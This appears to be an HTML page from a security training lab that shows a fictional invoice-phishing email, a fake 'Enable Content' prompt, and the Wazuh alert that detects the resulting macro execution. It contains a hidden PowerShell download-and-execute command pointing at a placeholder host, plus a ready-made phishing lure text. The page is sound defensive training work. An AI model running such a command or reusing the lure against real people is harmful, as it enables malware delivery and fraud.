@@ -1,0 +1,277 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Phishing Lure — End-User View (SOC Detection Lab)</title>
+<style>
+  :root{
+    --bg:#0b1020; --panel:#121a30; --panel-2:#0f1628; --ink:#e7ecf5; --muted:#9aa7c2;
+    --line:#223052; --accent:#38bdf8; --accent-2:#22d3ee; --danger:#f87171; --danger-bg:#2a1620;
+    --warn:#f59e0b; --warn-bg:#2a2010; --ok:#34d399; --chip:#1b2742;
+    --shadow:0 10px 30px rgba(0,0,0,.35);
+    --mono:ui-monospace,SFMono-Regular,Menlo,Consolas,"Liberation Mono",monospace;
+    --sans:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;
+  }
+  *{box-sizing:border-box}
+  body{margin:0;background:radial-gradient(1200px 600px at 70% -10%,#13203f 0%,var(--bg) 55%);
+    color:var(--ink);font-family:var(--sans);line-height:1.55;-webkit-font-smoothing:antialiased}
+  .wrap{max-width:1040px;margin:0 auto;padding:0 20px 80px}
+
+  /* lab banner */
+  .labbar{position:sticky;top:0;z-index:50;background:linear-gradient(90deg,#3b1113,#2a1620);
+    border-bottom:1px solid #5b2330;color:#ffd9d9;font-size:13px;letter-spacing:.2px}
+  .labbar .inner{max-width:1040px;margin:0 auto;padding:9px 20px;display:flex;gap:10px;align-items:center;flex-wrap:wrap}
+  .labbar b{color:#fff}
+  .pulse{display:inline-block;width:9px;height:9px;border-radius:50%;background:var(--danger);
+    box-shadow:0 0 0 0 rgba(248,113,113,.7);animation:p 2s infinite}
+  @keyframes p{0%{box-shadow:0 0 0 0 rgba(248,113,113,.6)}70%{box-shadow:0 0 0 10px rgba(248,113,113,0)}100%{box-shadow:0 0 0 0 rgba(248,113,113,0)}}
+
+  header.hero{padding:46px 0 10px}
+  .kicker{font-family:var(--mono);font-size:12.5px;letter-spacing:3px;text-transform:uppercase;color:var(--accent)}
+  h1{font-size:clamp(26px,4vw,40px);line-height:1.1;margin:10px 0 8px;letter-spacing:-.5px}
+  .sub{color:var(--muted);max-width:720px;font-size:16px}
+
+  .steplabel{display:flex;align-items:center;gap:12px;margin:54px 0 16px}
+  .steplabel .n{font-family:var(--mono);font-weight:700;color:#06121f;background:var(--accent);
+    width:30px;height:30px;border-radius:8px;display:grid;place-items:center;font-size:15px;box-shadow:var(--shadow)}
+  .steplabel h2{font-size:20px;margin:0;letter-spacing:-.2px}
+  .steplabel .tag{margin-left:auto;font-family:var(--mono);font-size:11.5px;color:var(--muted);
+    border:1px solid var(--line);padding:3px 9px;border-radius:999px}
+
+  /* ===== email client mock ===== */
+  .mail{background:var(--panel);border:1px solid var(--line);border-radius:14px;overflow:hidden;box-shadow:var(--shadow)}
+  .mail .toolbar{display:flex;gap:6px;align-items:center;padding:10px 14px;background:var(--panel-2);border-bottom:1px solid var(--line);
+    font-size:13px;color:var(--muted)}
+  .mail .toolbar .btn{padding:5px 10px;border:1px solid var(--line);border-radius:7px;color:var(--ink);background:#0d1426}
+  .mail .toolbar .sp{flex:1}
+  .extbanner{display:flex;gap:10px;align-items:flex-start;background:var(--warn-bg);border-bottom:1px solid #4a3a12;
+    color:#ffe6ad;padding:10px 16px;font-size:13px}
+  .extbanner .i{font-size:16px;line-height:1.2}
+  .mhead{padding:18px 18px 8px}
+  .subject{font-size:19px;font-weight:650;margin:0 0 12px;display:flex;align-items:center;gap:10px;flex-wrap:wrap}
+  .prio{font-family:var(--mono);font-size:10.5px;letter-spacing:1px;background:var(--danger-bg);color:#ffb4b4;
+    border:1px solid #5b2330;padding:3px 7px;border-radius:5px}
+  .senderrow{display:flex;gap:12px;align-items:center}
+  .avatar{width:42px;height:42px;border-radius:50%;background:linear-gradient(135deg,#334,#223);display:grid;place-items:center;
+    font-weight:700;color:#cfe;flex:none;border:1px solid var(--line)}
+  .sfrom{font-size:14px}
+  .sfrom .name{font-weight:600}
+  .sfrom .addr{color:var(--muted);font-family:var(--mono);font-size:12.5px}
+  .sto{color:var(--muted);font-size:12.5px;margin-top:2px}
+  .mbody{padding:10px 18px 20px;font-size:14.5px;color:#dfe6f4}
+  .mbody p{margin:12px 0}
+  .attach{display:inline-flex;align-items:center;gap:12px;margin:8px 0 2px;padding:12px 14px;background:#0d1426;
+    border:1px solid var(--line);border-radius:10px}
+  .attach .ic{width:40px;height:40px;border-radius:7px;background:#17305c;display:grid;place-items:center;color:#bfe0ff;
+    font-family:var(--mono);font-size:11px;font-weight:700;border:1px solid #27467f}
+  .attach .fn{font-weight:600}.attach .fs{color:var(--muted);font-size:12px}
+  .btn-primary{display:inline-block;margin-top:4px;background:linear-gradient(180deg,#2aa7e6,#1787c6);color:#fff;
+    border:0;padding:11px 18px;border-radius:9px;font-weight:600;font-size:14px}
+
+  /* flag markers */
+  .flag{display:inline-grid;place-items:center;width:20px;height:20px;border-radius:50%;background:var(--danger);
+    color:#2a0b0b;font-weight:800;font-size:12px;font-family:var(--mono);vertical-align:middle;margin:0 4px;
+    box-shadow:0 0 0 3px rgba(248,113,113,.18)}
+
+  /* flag legend */
+  .legend{margin-top:16px;display:grid;grid-template-columns:1fr 1fr;gap:10px}
+  @media(max-width:720px){.legend{grid-template-columns:1fr}}
+  .flagcard{display:flex;gap:12px;background:var(--panel-2);border:1px solid var(--line);border-left:3px solid var(--danger);
+    border-radius:10px;padding:12px 14px}
+  .flagcard .num{flex:none}
+  .flagcard h4{margin:0 0 3px;font-size:14px}
+  .flagcard p{margin:0;color:var(--muted);font-size:13px}
+
+  /* doc view */
+  .docwin{background:#1f2430;border:1px solid var(--line);border-radius:12px;overflow:hidden;box-shadow:var(--shadow)}
+  .docwin .ribbon{background:#2b5a9e;color:#eaf2ff;padding:8px 14px;font-size:13px;display:flex;gap:10px;align-items:center}
+  .docwin .ribbon .dot{width:11px;height:11px;border-radius:50%;background:#e9eef7;opacity:.5}
+  .secwarn{display:flex;gap:12px;align-items:center;background:#fff7d6;color:#5a4a00;padding:10px 14px;font-size:13.5px;
+    border-bottom:1px solid #e3cf7a}
+  .secwarn .enable{margin-left:auto;background:#f0c000;color:#3a2f00;border:1px solid #c9a200;padding:7px 14px;border-radius:6px;
+    font-weight:700;font-size:13px;white-space:nowrap}
+  .page{background:#f4f5f7;color:#20242c;padding:30px 34px;min-height:220px}
+  .page .seal{width:58px;height:58px;border-radius:50%;border:3px solid #9aa;display:grid;place-items:center;margin:0 auto 14px;
+    color:#778;font-family:var(--mono);font-size:10px;text-align:center;font-weight:700}
+  .page h3{text-align:center;margin:0 0 6px;color:#2b2f38}
+  .page .blur{color:#6b7280;text-align:center;max-width:520px;margin:6px auto;font-size:14px}
+  .page .ghost{filter:blur(3px);opacity:.45;max-width:560px;margin:18px auto 0}
+  .page .ghost p{height:9px;background:#c3c8d2;border-radius:3px;margin:8px 0}
+  .page .ghost p:nth-child(2){width:88%}.page .ghost p:nth-child(3){width:94%}.page .ghost p:nth-child(4){width:70%}
+
+  /* code / terminal */
+  .term{background:#070b16;border:1px solid var(--line);border-radius:12px;overflow:hidden;box-shadow:var(--shadow)}
+  .term .bar{display:flex;gap:7px;align-items:center;padding:10px 14px;background:#0c1322;border-bottom:1px solid var(--line)}
+  .term .bar i{width:11px;height:11px;border-radius:50%;display:inline-block}
+  .term .bar .r{background:#ff5f57}.term .bar .y{background:#febc2e}.term .bar .g{background:#28c840}
+  .term .bar .t{margin-left:8px;color:var(--muted);font-family:var(--mono);font-size:12px}
+  .term pre{margin:0;padding:16px 18px;font-family:var(--mono);font-size:12.9px;line-height:1.7;color:#cfe3ff;
+    overflow-x:auto;white-space:pre}
+  .c-cmd{color:#7ee787}.c-flag{color:#ffa657}.c-str{color:#a5d6ff}.c-com{color:#6e7a94}.c-warn{color:#ff7b72;font-weight:600}
+
+  .flow{display:flex;align-items:center;gap:14px;flex-wrap:wrap;margin:18px 0}
+  .node{background:var(--panel);border:1px solid var(--line);border-radius:10px;padding:12px 16px;text-align:center;min-width:150px}
+  .node .t{font-family:var(--mono);font-size:13px;color:#cfe}
+  .node .d{font-size:11.5px;color:var(--muted);margin-top:3px}
+  .node.bad{border-color:#5b2330;background:var(--danger-bg)}
+  .arrow{color:var(--accent);font-size:22px;font-weight:700}
+
+  /* wazuh alert */
+  .alert{background:var(--panel);border:1px solid var(--line);border-radius:14px;overflow:hidden;box-shadow:var(--shadow)}
+  .alert .top{display:flex;align-items:center;gap:12px;padding:14px 18px;background:linear-gradient(90deg,#2a1620,#141b30);border-bottom:1px solid var(--line)}
+  .lvl{font-family:var(--mono);font-weight:800;background:var(--danger);color:#2a0b0b;padding:6px 10px;border-radius:8px;font-size:13px}
+  .alert .top .title{font-weight:650}
+  .alert .top .rid{margin-left:auto;font-family:var(--mono);color:var(--muted);font-size:12.5px}
+  .kv{display:grid;grid-template-columns:200px 1fr;gap:1px;background:var(--line)}
+  @media(max-width:620px){.kv{grid-template-columns:150px 1fr}}
+  .kv .k,.kv .v{background:var(--panel);padding:9px 16px;font-size:13px}
+  .kv .k{color:var(--muted);font-family:var(--mono);font-size:12px}
+  .kv .v{font-family:var(--mono);color:#dfe8fb}
+  .kv .v .hl{color:#ffb4b4}
+  .mitre{display:flex;gap:8px;flex-wrap:wrap;padding:14px 16px}
+  .mitre .t{font-family:var(--mono);font-size:12px;background:var(--chip);border:1px solid var(--line);color:#bfe0ff;padding:5px 10px;border-radius:999px}
+
+  .note{background:var(--panel-2);border:1px solid var(--line);border-left:3px solid var(--accent);border-radius:10px;
+    padding:14px 16px;color:var(--muted);font-size:13.5px;margin-top:16px}
+  .note b{color:var(--ink)}
+  footer{margin-top:60px;padding-top:22px;border-top:1px solid var(--line);color:var(--muted);font-size:13px;text-align:center}
+  a{color:var(--accent)}
+</style>
+</head>
+<body>
+
+<div class="labbar"><div class="inner">
+  <span class="pulse"></span>
+  <b>SIMULATED PHISHING LURE</b> — SOC Detection Lab. Fictional companies, people and domains. Not a real message, and not functional. Built for training &amp; portfolio documentation only.
+</div></div>
+
+<div class="wrap">
+  <header class="hero">
+    <div class="kicker">End-User Perspective</div>
+    <h1>What the phishing attack looks like to the victim</h1>
+    <p class="sub">Before a single Wazuh alert fires, this is all the end user sees: an ordinary-looking email with an attachment. This walkthrough follows the lure from the inbox to the moment the payload runs — and shows the exact point where it becomes the telemetry my detection rules catch.</p>
+  </header>
+
+  <!-- STEP 1 -->
+  <div class="steplabel"><div class="n">1</div><h2>The email lands in the inbox</h2><div class="tag">victim: Accounts Payable</div></div>
+
+  <div class="mail">
+    <div class="toolbar">
+      <span class="btn">↩ Reply</span><span class="btn">↪ Forward</span><span class="btn">🗑 Delete</span>
+      <span class="sp"></span><span>Inbox · 1 of 214</span>
+    </div>
+    <div class="extbanner">
+      <span class="i">⚠️</span>
+      <span><b>[EXTERNAL]</b> This message originated outside Northwind Logistics. Do not click links or open attachments unless you recognize the sender and know the content is safe. <span class="flag">2</span></span>
+    </div>
+    <div class="mhead">
+      <div class="subject">
+        ACTION REQUIRED: Overdue Invoice #INV-98217 — payment due within 24 hours
+        <span class="prio">⚑ HIGH IMPORTANCE</span><span class="flag">3</span>
+      </div>
+      <div class="senderrow">
+        <div class="avatar">NB</div>
+        <div>
+          <div class="sfrom"><span class="name">Northwind Billing Dept</span>
+            &lt;<span class="addr">billing@northwind-log1stics.com</span>&gt; <span class="flag">1</span></div>
+          <div class="sto">to: j.carter@northwind-logistics.com &nbsp;·&nbsp; reply-to: <span style="color:#ffb4b4">remit-billing@secure-mailcloud.ru</span> <span class="flag">6</span></div>
+        </div>
+      </div>
+    </div>
+    <div class="mbody">
+      <p>Dear Valued Customer, <span class="flag">4</span></p>
+      <p>Our records show invoice <b>#INV-98217</b> in the amount of <b>$14,980.00</b> remains <b>unpaid and overdue</b>. To avoid a late-payment penalty and possible suspension of your account, please review the attached invoice and confirm remittance <b>within 24 hours</b>.</p>
+      <p>The attached document is secured. You may be prompted to <b>enable editing and enable content</b> to view the invoice details.</p>
+      <div class="attach">
+        <div class="ic">DOCM</div>
+        <div><div class="fn">Invoice_98217.docm</div><div class="fs">Word Macro-Enabled Document · 86 KB <span class="flag">5</span></div></div>
+      </div>
+      <p><button class="btn-primary">Open &amp; Review Invoice</button></p>
+      <p style="color:var(--muted);font-size:13px">Regards,<br>Accounts Receivable · Northwind Billing</p>
+    </div>
+  </div>
+
+  <div class="legend">
+    <div class="flagcard"><div class="num"><span class="flag">1</span></div><div><h4>Lookalike sender domain</h4><p>northwind-log<b>1</b>stics.com uses a numeral “1” in place of the “i”. The real domain is northwind-logistics.com.</p></div></div>
+    <div class="flagcard"><div class="num"><span class="flag">2</span></div><div><h4>External-sender banner ignored</h4><p>The mail gateway flagged it as external. The victim opened it anyway — the human layer that no SIEM can patch.</p></div></div>
+    <div class="flagcard"><div class="num"><span class="flag">3</span></div><div><h4>Urgency &amp; threat</h4><p>“Within 24 hours,” “penalty,” “suspension.” Pressure is engineered to short-circuit scrutiny.</p></div></div>
+    <div class="flagcard"><div class="num"><span class="flag">4</span></div><div><h4>Generic greeting</h4><p>“Dear Valued Customer” — a real billing contact would use the recipient’s name and a known account number.</p></div></div>
+    <div class="flagcard"><div class="num"><span class="flag">5</span></div><div><h4>Macro-enabled attachment</h4><p>A genuine invoice is a PDF. A <b>.docm</b> exists to carry a VBA macro — the delivery mechanism for the payload.</p></div></div>
+    <div class="flagcard"><div class="num"><span class="flag">6</span></div><div><h4>Mismatched reply-to</h4><p>Replies silently route to an unrelated foreign domain, not the sender shown.</p></div></div>
+  </div>
+
+  <!-- STEP 2 -->
+  <div class="steplabel"><div class="n">2</div><h2>The document asks to “Enable Content”</h2><div class="tag">the trap</div></div>
+
+  <div class="docwin">
+    <div class="ribbon"><span class="dot"></span><span class="dot"></span><span class="dot"></span>&nbsp;Invoice_98217.docm — Word</div>
+    <div class="secwarn">
+      <span>🛡️ <b>SECURITY WARNING</b>&nbsp; Macros have been disabled.</span>
+      <span class="enable">Enable Content</span>
+    </div>
+    <div class="page">
+      <div class="seal">PROTECTED<br>VIEW</div>
+      <h3>This document is protected</h3>
+      <p class="blur">This file was created in an online version of Word. To view the invoice, click <b>Enable Editing</b> and then <b>Enable Content</b>.</p>
+      <div class="ghost"><p></p><p></p><p></p><p></p></div>
+    </div>
+  </div>
+  <div class="note">The “protected document” page is the payload’s only job at this stage: convince the user to click <b>Enable Content</b>. That single click is <b>User Execution — T1204.002</b>. The moment it happens, the VBA macro runs and the attack goes from a picture to a process.</div>
+
+  <!-- STEP 3 -->
+  <div class="steplabel"><div class="n">3</div><h2>What happens the instant they click</h2><div class="tag">now it’s telemetry</div></div>
+
+  <p class="sub" style="margin-bottom:6px">The macro doesn’t “look” like anything to the user — the document may just appear blank or show a fake invoice. Underneath, Word spawns a shell:</p>
+
+  <div class="flow">
+    <div class="node bad"><div class="t">WINWORD.EXE</div><div class="d">trusted Office process</div></div>
+    <div class="arrow">→</div>
+    <div class="node bad"><div class="t">powershell.exe</div><div class="d">child process · hidden</div></div>
+    <div class="arrow">→</div>
+    <div class="node"><div class="t">recon · persistence</div><div class="d">T1082 · T1547.001</div></div>
+  </div>
+
+  <div class="term">
+    <div class="bar"><i class="r"></i><i class="y"></i><i class="g"></i><span class="t">VBA macro → child process (as recorded by Windows Event ID 4688)</span></div>
+<pre><span class="c-com"># The VBA macro's Shell() call — what the "invoice" actually executes</span>
+<span class="c-cmd">powershell.exe</span> <span class="c-flag">-NoProfile -WindowStyle Hidden</span> <span class="c-flag">-Command</span> <span class="c-str">"IEX (New-Object Net.WebClient).DownloadString('http://45.craft.ed/stage1.ps1')"</span>
+
+<span class="c-com"># Parent process recorded by the endpoint:</span>
+  ParentProcessName : <span class="c-warn">C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE</span>
+  NewProcessName    : <span class="c-warn">C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</span></pre>
+  </div>
+
+  <div class="note"><b>How the lab reproduces this safely:</b> no real macro or malware is used. <a href="attack-simulation.ps1">attack-simulation.ps1</a> copies <code>cmd.exe</code> to a file named <code>winword.exe</code> (masquerading, <b>T1036</b>) and has it launch PowerShell, producing the identical parent→child 4688 event with a benign <code>Get-Date</code> payload. Full command-by-command mapping is in <a href="ATTACK-COMMANDS.md">ATTACK-COMMANDS.md</a>.</div>
+
+  <!-- STEP 4 -->
+  <div class="steplabel"><div class="n">4</div><h2>What the SOC analyst sees — same second</h2><div class="tag">defender view</div></div>
+
+  <p class="sub" style="margin-bottom:6px">The victim noticed nothing. On the Wazuh dashboard, the lead alert fires:</p>
+
+  <div class="alert">
+    <div class="top"><span class="lvl">LVL 12</span><span class="title">Office app spawned a command interpreter — possible phishing macro execution</span><span class="rid">rule 100100</span></div>
+    <div class="kv">
+      <div class="k">agent.name</div><div class="v">wrk-target</div>
+      <div class="k">rule.groups</div><div class="v">phishing</div>
+      <div class="k">win.eventdata.parentImage</div><div class="v"><span class="hl">...\winword.exe</span></div>
+      <div class="k">win.eventdata.newProcessName</div><div class="v"><span class="hl">...\powershell.exe</span></div>
+      <div class="k">win.eventdata.commandLine</div><div class="v"><span class="hl">powershell -nop -w hidden ...</span></div>
+      <div class="k">source</div><div class="v">Windows Event ID 4688 → base rule 67027</div>
+    </div>
+    <div class="mitre">
+      <span class="t">T1566.001 — Spearphishing Attachment</span>
+      <span class="t">T1204.002 — User Execution</span>
+      <span class="t">T1059.001 — PowerShell</span>
+    </div>
+  </div>
+
+  <div class="note">From here it’s an analyst’s job: triage the alert, read the raw fields, and pivot. In this lab that investigation is written up end-to-end in <a href="../investigations/INC-0001-report.md">INC-0001</a> — including the detail that the “Word” binary was running from the user’s Temp folder, exposing the masquerade the alert summary never named.</div>
+
+  <footer>
+    SOC Detection Lab — Phishing Intrusion Detection with Wazuh · End-user perspective.<br>
+    All names, domains and content are fictional and for security training only.
+  </footer>
+</div>
+</body>
+</html>
